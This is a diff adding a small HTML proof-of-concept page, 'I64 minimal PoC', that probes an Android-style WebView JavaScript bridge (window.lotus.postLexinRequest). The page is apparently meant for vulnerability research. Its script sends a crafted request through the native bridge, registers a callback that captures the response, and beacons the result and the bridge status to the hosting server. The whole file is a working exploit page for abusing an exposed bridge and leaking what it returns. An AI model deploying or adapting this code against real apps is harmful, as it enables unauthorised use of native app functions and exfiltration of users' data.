@@ -1,0 +1,80 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>I64 minimal PoC</title>
+<style>
+body{font-family:monospace;padding:16px}
+pre{white-space:pre-wrap;word-break:break-all}
+</style>
+</head>
+<body>
+<h3>I64 minimal PoC</h3>
+<div>case: <span id="case"></span></div>
+<div>bridge: <span id="bridge">waiting...</span></div>
+<pre id="out"></pre>
+
+<script>
+const CASE = new URLSearchParams(location.search).get("case") || "min";
+document.getElementById("case").textContent = CASE;
+const out = document.getElementById("out");
+
+function beacon(kind, value) {
+  new Image().src = "/beacon?kind=" + encodeURIComponent(kind)
+    + "&case=" + encodeURIComponent(CASE)
+    + "&v=" + encodeURIComponent(value || "")
+    + "&t=" + Date.now();
+}
+
+window.fqlcustomCallBack = function (res) {
+  let s;
+  try {
+    s = typeof res === "string" ? res : JSON.stringify(res);
+  } catch (e) {
+    s = String(res);
+  }
+  out.textContent = s;
+  beacon("callback", s);
+};
+
+let tries = 0;
+
+function send() {
+  if (!window.lotus || typeof window.lotus.postLexinRequest !== "function") {
+    if (++tries < 20) {
+      setTimeout(send, 300);
+      return;
+    }
+    document.getElementById("bridge").textContent = "missing";
+    beacon("bridge_missing", "timeout");
+    return;
+  }
+
+  document.getElementById("bridge").textContent = "present";
+  beacon("bridge_present", "true");
+
+  const payload = {
+    callBackName: "fqlcustomCallBack",
+    url: location.origin + "/collect?case=webview_" + encodeURIComponent(CASE),
+    requestId: "req-" + CASE,
+    data: {
+      scene: "HOME6.1",
+      probe: "i64-min",
+      case: CASE
+    }
+  };
+
+  try {
+    beacon("called", "start");
+    window.lotus.postLexinRequest(JSON.stringify(payload));
+    beacon("called", "returned");
+  } catch (e) {
+    beacon("call_error", String(e));
+  }
+}
+
+setTimeout(send, 600);
+</script>
+</body>
+</html>
